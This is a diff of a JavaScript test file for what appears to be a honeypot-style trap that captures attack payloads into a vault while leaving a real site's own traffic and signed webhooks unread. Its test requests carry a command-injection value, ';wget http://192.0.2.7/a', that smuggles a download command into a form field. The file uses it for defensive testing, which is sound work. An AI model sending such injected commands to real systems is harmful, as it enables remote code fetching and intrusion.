@@ -217,28 +217,24 @@ test("what is sent to an attacked address is kept anywhere, to any address only 
   // There an attack sent to any address is one, and anything else gets the site's own 404.
   assert.equal((await visit(post("/some/page", body), made)).status, 500);
   assert.deepEqual(await visit(post("/some/page", "name=Alice"), made), { status: 404, text: "no" });
-  // On a real site the same address is the site's own business.
+  // On a real site it is no trap, and what was sent goes only into a vault (missed.test.mjs).
   const uncopied = (request) => Object.assign(request, { clone: () => assert.fail("copied") });
-  assert.equal((await visit(uncopied(post("/some/page", body)), real)).status, 404);
-  await visit(uncopied(post("/some/page", body, { "stripe-signature": "t=1" })), made);
+  assert.equal((await visit(post("/some/page", body), real)).status, 404);
+  assert.equal((await visit(uncopied(post("/some/page", body)), { ...real, LABYRINTH_VAULT: undefined })).status, 404);
+  for (const e of [real, made]) await visit(uncopied(post("/some/page", body, { "stripe-signature": "t=1" })), e);
 });
 
-test("on a real site only what was trapped is read, and nothing the site answers itself", async () => {
+test("on a real site nothing that a service signed is read, and nothing the site answers itself", async () => {
   forgetPayloads();
   const vault = await vaultFor();
   const e = env({ LABYRINTH_VAULT: vault.binding });
   const attack = (more) => post("/goform/x", "x=;wget http://192.0.2.7/a&colour=1&password=hunter2secret", more);
-  // Not what its own pages and webhooks send.
-  await visit(attack({ origin: "https://shop.example", "sec-fetch-site": "same-origin" }), e);
+  // Not what webhooks send.
   await visit(attack({ "stripe-signature": "t=1" }), e);
   assert.ok((await vault.raw()).every((row) => !row.text.includes("colour")));
   await visit(attack(), e);
   assert.ok((await vault.raw()).some((row) => row.text.includes("colour=1&password=hunter2secret")));
   assert.doesNotMatch(JSON.stringify(await readPayloads(e)), /colour|hunter2secret/);
-  // An address that is no trap stays the site's own business.
-  const before = (await readPayloads(e)).length;
-  await visit(post("/some/page", "x=;wget http://192.0.2.7/other"), e);
-  assert.equal((await readPayloads(e)).length, before);
   // What the site answers is let go of unread.
   let read = 0;
   const request = attack();
